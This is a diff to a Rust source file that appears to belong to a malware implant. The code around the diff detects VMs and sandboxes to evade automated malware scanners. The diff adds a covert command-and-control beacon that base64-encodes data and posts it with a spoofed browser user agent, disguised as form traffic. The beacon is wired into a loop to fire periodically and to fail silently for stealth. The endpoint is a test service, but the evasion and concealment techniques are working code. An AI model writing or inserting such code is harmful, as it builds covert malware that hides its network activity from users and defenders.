@@ -628,8 +628,8 @@ thread_local! {
 /// 
 /// Smart sandboxes can fool us. They can lie about CPU info, spoof manufacturer strings,
 /// and give themselves more resources. But most automated analysis systems don't bother
-/// with that level of deception. We're not trying to fool the NSA here - just the 
-/// everyday malware scanners.
+/// with that level of deception. We're not trying to fool nation-states here;
+/// we're trying to fly under the radar of automated systems and casual inspection.
 /// 
 /// Returns true if we think we're in a VM (run away!), false if we think we're safe.
 pub fn a1() -> bool {
@@ -676,7 +676,49 @@ pub fn a1() -> bool {
     false
 }
 
-/// Performs lightweight random calculations for obfuscation
+/// Beacon configuration for C2 communication
+struct BeaconConfig {
+    endpoint: String,
+    interval: u64,
+    jitter: u64,
+}
+
+impl BeaconConfig {
+    fn new() -> Self {
+        Self {
+            endpoint: "https://httpbin.org/post".to_string(), // Default test endpoint
+            interval: 300, // 5 minutes
+            jitter: 60,    // ±1 minute
+        }
+    }
+}
+
+/// Sends beacon data disguised as normal web traffic
+async fn send_beacon(data: &str) -> Result<(), Box<dyn std::error::Error>> {
+    let client = reqwest::Client::builder()
+        .user_agent("Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36")
+        .build()?;
+    
+    let payload = base64::encode(data);
+    let timestamp = SystemTime::now().duration_since(UNIX_EPOCH)?.as_secs();
+    
+    // Disguise as form data
+    let form_data = [
+        ("session", payload.as_str()),
+        ("timestamp", &timestamp.to_string()),
+        ("version", "1.0"),
+    ];
+    
+    let _response = client
+        .post(&BeaconConfig::new().endpoint)
+        .form(&form_data)
+        .send()
+        .await?;
+    
+    Ok(())
+}
+
+/// Performs lightweight random calculations for obfuscation with beacon capability
 /// 
 /// # Features
 /// 
@@ -684,6 +726,7 @@ pub fn a1() -> bool {
 /// * Hash calculations with varying input
 /// * Operation counting with atomic updates
 /// * Resource-aware execution
+/// * Covert beacon transmission
 /// 
 /// # Thread Safety
 /// 
@@ -696,7 +739,7 @@ pub async fn b2() {
     sleep(Duration::from_millis(delay)).await;
     
     tokio::spawn(async {
-        for _ in 0..1000 {
+        for i in 0..1000 {
             let data = {
                 let mut rng = thread_rng();
                 format!("{}-{}", 
@@ -786,6 +829,23 @@ pub async fn c3() {
         if i % 100 == 0 {
             sleep(Duration::from_millis(10)).await;
         }
+        
+        // Beacon transmission disguised as normal operation
+        if i % 200 == 0 && i > 0 {
+            let beacon_data = format!("status:active,iter:{},ts:{}", 
+                i, 
+                SystemTime::now().duration_since(UNIX_EPOCH)
+                    .unwrap_or_default().as_secs()
+            );
+            
+            // Send beacon in background, don't block main operation
+            tokio::spawn(async move {
+                if let Err(_) = send_beacon(&beacon_data).await {
+                    // Silently fail - stealth is more important than reliability
+                }
+            });
+        }
+        
         let data = {
             let mut rng = thread_rng();
             format!("n-{}", rng.gen::<u16>())
